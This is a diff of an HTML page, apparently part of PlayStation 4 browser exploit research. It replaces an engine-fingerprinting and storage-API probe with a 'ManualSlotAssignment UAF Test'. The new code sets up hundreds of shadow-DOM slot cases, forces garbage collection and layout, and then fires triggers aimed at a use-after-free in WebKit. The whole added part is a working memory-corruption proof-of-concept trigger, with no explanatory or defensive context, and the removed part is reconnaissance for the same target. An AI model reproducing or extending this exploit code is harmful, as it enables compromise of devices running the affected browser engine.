@@ -1,231 +1,76 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="utf-8"><title>IDB Phase 3 - PS4</title></head>
 <body>
-<h2>IDB Phase 3 - Engine Fingerprint + Alt Storage</h2>
-<pre id="out"></pre>
+<button onclick="runTest()">Run ManualSlotAssignment UAF Test</button>
+<pre id="log"></pre>
 <script>
-var out = document.getElementById("out");
-function log(msg) { out.textContent += msg + "\n"; }
-function section(t) { log("\n=== " + t + " ==="); }
-function check(l, v) { log(l + ": " + String(v)); }
+const logEl = document.getElementById('log');
+function log(msg) {
+    logEl.textContent += msg + '\n';
+}
 
-// ─── 1. Engine fingerprint ───────────────────────────────────────────────────
-section("1. ENGINE FINGERPRINT");
-check("userAgent", navigator.userAgent);
-check("platform", navigator.platform);
-check("vendor", navigator.vendor);
-check("appVersion", navigator.appVersion);
-
-// JSC version via Error stack format
-try {
-    var e = new Error();
-    check("stack format", e.stack ? e.stack.split("\n")[0] : "no stack");
-} catch(ex) { check("stack", "N/A"); }
-
-// WebKit build via CSS
-var style = document.createElement("div").style;
-check("webkitAppearance", typeof style.webkitAppearance);
-check("CSS grid", typeof style.grid);
-check("CSS gap", typeof style.gap);
-
-// ─── 2. IDBFactory static (not prototype) ───────────────────────────────────
-section("2. IDBFactory static methods");
-check("IDBFactory.databases (static)", typeof IDBFactory.databases);
-check("IDBFactory.cmp (static)", typeof IDBFactory.cmp);
-check("IDBFactory.open (static)", typeof IDBFactory.open);
-
-// Try databases as static
-try {
-    var r = IDBFactory.databases();
-    check("IDBFactory.databases()", typeof r);
-} catch(e) { check("IDBFactory.databases()", e.name + ": " + e.message); }
-
-// ─── 3. IDBFactory.prototype.databases via Promise ──────────────────────────
-section("3. databases() Promise behavior");
-try {
-    var prom = IDBFactory.prototype.databases.call(window);
-    check("databases.call(window) type", typeof prom);
-    if (prom && typeof prom.then === "function") {
-        prom.then(function(list) {
-            check("databases() resolved", JSON.stringify(list));
-        }).catch(function(err) {
-            check("databases() rejected", err.name + ": " + err.message);
-        });
+function gc() {
+    function gcRec(n) {
+        if (n < 1)
+            return {};
+        var temp = {i: "ab" + i + (i / 100000)};
+        temp += "foo";
+        gcRec(n - 1);
     }
-} catch(e) { check("databases.call(window)", e.name + ": " + e.message); }
+    for (var i = 0; i < 10000; i++)
+        gcRec(10);
+}
 
-// ─── 4. WebSQL ───────────────────────────────────────────────────────────────
-section("4. WebSQL");
-check("openDatabase", typeof window.openDatabase);
-if (typeof window.openDatabase === "function") {
+function setup(ghosts, pumps) {
+    const host = document.body.appendChild(document.createElement('div'));
+    const shadowRoot = host.attachShadow({ mode: 'open', slotAssignment: 'manual' });
+
+    const targetSlot = shadowRoot.appendChild(document.createElement('slot'));
+    const otherSlot = shadowRoot.appendChild(document.createElement('slot'));
+    const childA = host.appendChild(document.createElement('span'));
+    const childB = host.appendChild(document.createElement('span'));
+    targetSlot.assign(childA);
+    otherSlot.assign(childB);
+
+    for (let i = 0; i < ghosts; ++i)
+        shadowRoot.appendChild(document.createElement('slot')).remove();
+
+    return { host, targetSlot, pumps };
+}
+
+function trigger({ host, targetSlot, pumps }) {
+    for (let i = 0; i < pumps; ++i)
+        targetSlot.assignedNodes();
+
+    targetSlot.assign(host.appendChild(document.createElement('span')));
+    host.remove();
+}
+
+function runTest() {
+    logEl.textContent = '';
+    log('[1] Iniciando setup...');
     try {
-        var wsdb = window.openDatabase("ps4test", "1.0", "PS4 Test", 5 * 1024 * 1024);
-        check("openDatabase()", wsdb ? "OK - " + typeof wsdb : "null");
-        if (wsdb) {
-            wsdb.transaction(function(tx) {
-                tx.executeSql("CREATE TABLE IF NOT EXISTS t (id INTEGER PRIMARY KEY, v TEXT)");
-                tx.executeSql("INSERT INTO t (v) VALUES (?)", ["hello"]);
-                tx.executeSql("SELECT * FROM t", [], function(tx2, rs) {
-                    check("WebSQL SELECT rows", rs.rows.length);
-                }, function(tx2, err) {
-                    check("WebSQL SELECT err", err.message);
-                });
-            });
+        const cases = [];
+        for (let ghosts = 20; ghosts <= 100; ghosts += 10)
+            for (let pumps = ghosts; pumps <= ghosts * 3; ++pumps)
+                cases.push(setup(ghosts, pumps));
+
+        log('[2] Cases criados: ' + cases.length + '. Executando gc()...');
+        gc();
+
+        log('[3] Forcando layout (offsetHeight)...');
+        document.body.offsetHeight;
+
+        log('[4] Executando triggers...');
+        for (let idx = 0; idx < cases.length; idx++) {
+            trigger(cases[idx]);
         }
-    } catch(e) { check("openDatabase()", "FAIL: " + e.message); }
-} else {
-    check("WebSQL", "not available");
+
+        log('[5] Concluido sem crash.');
+    } catch (e) {
+        log('[ERRO] ' + e.name + ': ' + e.message);
+    }
 }
-
-// ─── 5. StorageManager / navigator.storage ──────────────────────────────────
-section("5. StorageManager");
-check("navigator.storage", typeof navigator.storage);
-if (navigator.storage) {
-    var smProps = Object.getOwnPropertyNames(Object.getPrototypeOf(navigator.storage));
-    check("StorageManager methods", smProps.join(", "));
-    try {
-        navigator.storage.estimate().then(function(est) {
-            check("storage.estimate quota", est.quota);
-            check("storage.estimate usage", est.usage);
-        }).catch(function(e) { check("storage.estimate", "ERR: " + e.message); });
-    } catch(e) { check("storage.estimate()", "FAIL: " + e.message); }
-    try {
-        navigator.storage.persisted().then(function(p) {
-            check("storage.persisted()", p);
-        }).catch(function(e) { check("storage.persisted", "ERR: " + e.message); });
-    } catch(e) { check("storage.persisted()", "FAIL: " + e.message); }
-}
-
-// ─── 6. Cache API ────────────────────────────────────────────────────────────
-section("6. Cache API");
-check("window.caches", typeof window.caches);
-if (typeof window.caches !== "undefined") {
-    try {
-        window.caches.open("ps4-test").then(function(c) {
-            check("caches.open()", "OK - " + typeof c);
-        }).catch(function(e) { check("caches.open()", "ERR: " + e.message); });
-        window.caches.keys().then(function(k) {
-            check("caches.keys()", k.join(",") || "(empty)");
-        }).catch(function(e) { check("caches.keys()", "ERR: " + e.message); });
-    } catch(e) { check("Cache API", "FAIL: " + e.message); }
-}
-
-// ─── 7. LocalStorage / SessionStorage ───────────────────────────────────────
-section("7. Storage APIs");
-try {
-    localStorage.setItem("ps4-test", "1");
-    check("localStorage", "OK - len=" + localStorage.length);
-    localStorage.removeItem("ps4-test");
-} catch(e) { check("localStorage", "FAIL: " + e.message); }
-try {
-    sessionStorage.setItem("ps4-test", "1");
-    check("sessionStorage", "OK - len=" + sessionStorage.length);
-    sessionStorage.removeItem("ps4-test");
-} catch(e) { check("sessionStorage", "FAIL: " + e.message); }
-
-// ─── 8. window property scan for IDB-related hidden APIs ────────────────────
-section("8. window IDB/storage hidden properties");
-var idbRelated = [];
-var storageRelated = [];
-try {
-    var windowProps = [];
-    for (var k in window) { windowProps.push(k); }
-    // Also try Object.getOwnPropertyNames for non-enumerable
-    try {
-        var ownProps = Object.getOwnPropertyNames(window);
-        ownProps.forEach(function(p) { if (windowProps.indexOf(p) === -1) windowProps.push(p); });
-    } catch(ex) {}
-
-    windowProps.forEach(function(p) {
-        var pl = p.toLowerCase();
-        if (pl.indexOf("idb") !== -1 || pl.indexOf("indexed") !== -1) idbRelated.push(p);
-        if (pl.indexOf("storage") !== -1 || pl.indexOf("database") !== -1 || pl.indexOf("quota") !== -1) storageRelated.push(p);
-    });
-    check("IDB-related window props", idbRelated.length ? idbRelated.join(", ") : "(none)");
-    check("Storage-related window props", storageRelated.length ? storageRelated.join(", ") : "(none)");
-} catch(e) { check("window scan", "FAIL: " + e.message); }
-
-// ─── 9. SharedWorker deep probe ──────────────────────────────────────────────
-section("9. SharedWorker deep probe");
-try {
-    var swCode = [
-        "self.onconnect = function(e) {",
-        "  var port = e.ports[0];",
-        "  port.start();",
-        "  var r = {",
-        "    indexedDB: typeof self.indexedDB,",
-        "    IDBFactory: typeof self.IDBFactory,",
-        "    openDatabase: typeof self.openDatabase,",
-        "    caches: typeof self.caches,",
-        "    storage: typeof self.navigator,",
-        "    idbProto: 'N/A'",
-        "  };",
-        "  try {",
-        "    var methods = Object.getOwnPropertyNames(IDBFactory.prototype);",
-        "    r.idbProto = methods.join(',');",
-        "  } catch(ex) { r.idbProto = 'ERR:'+ex.message; }",
-        "  // Try databases() from worker context",
-        "  try {",
-        "    var p = IDBFactory.prototype.databases.call(self);",
-        "    r.databases_call = typeof p;",
-        "    if (p && p.then) {",
-        "      p.then(function(list){ port.postMessage(Object.assign(r, {databases: JSON.stringify(list)})); })",
-        "       .catch(function(err){ port.postMessage(Object.assign(r, {databases: 'ERR:'+err.message})); });",
-        "      return;",
-        "    }",
-        "  } catch(ex) { r.databases_call = 'ERR:'+ex.message; }",
-        "  port.postMessage(r);",
-        "};"
-    ].join("\n");
-
-    var sw = new SharedWorker(URL.createObjectURL(new Blob([swCode], {type:"application/javascript"})));
-    sw.port.start();
-    var swTimeout = setTimeout(function() { check("SharedWorker", "TIMEOUT"); }, 4000);
-    sw.port.onmessage = function(e) {
-        clearTimeout(swTimeout);
-        var d = e.data;
-        Object.keys(d).forEach(function(k) { check("SW." + k, d[k]); });
-    };
-    sw.onerror = function(e) {
-        clearTimeout(swTimeout);
-        check("SharedWorker", "ERR: " + e.message);
-    };
-} catch(e) { check("SharedWorker", "FAIL: " + e.message); }
-
-// ─── 10. Blob URL iframe - unique origin ─────────────────────────────────────
-section("10. Blob URL iframe (unique origin)");
-try {
-    var blobContent = [
-        "<!DOCTYPE html><html><head></head><body><script>",
-        "parent.postMessage({",
-        "  indexedDB: typeof window.indexedDB,",
-        "  IDBFactory: typeof window.IDBFactory,",
-        "  openDatabase: typeof window.openDatabase,",
-        "  origin: location.origin",
-        "}, '*');",
-        "<\/script></body></html>"
-    ].join("");
-    var blobUrl = URL.createObjectURL(new Blob([blobContent], {type:"text/html"}));
-    var bif = document.createElement("iframe");
-    bif.src = blobUrl;
-    bif.style.display = "none";
-    document.body.appendChild(bif);
-    var blobTimeout = setTimeout(function() { check("BlobFrame", "TIMEOUT"); }, 3000);
-    window.addEventListener("message", function blobMsg(ev) {
-        if (ev.data && ev.data.origin !== undefined) {
-            clearTimeout(blobTimeout);
-            window.removeEventListener("message", blobMsg);
-            var d = ev.data;
-            check("BlobFrame.origin", d.origin);
-            check("BlobFrame.indexedDB", d.indexedDB);
-            check("BlobFrame.IDBFactory", d.IDBFactory);
-            check("BlobFrame.openDatabase", d.openDatabase);
-        }
-    });
-} catch(e) { check("BlobFrame", "FAIL: " + e.message); }
-
-log("\n=== FIM FASE 3 ===");
 </script>
 </body>
 </html>
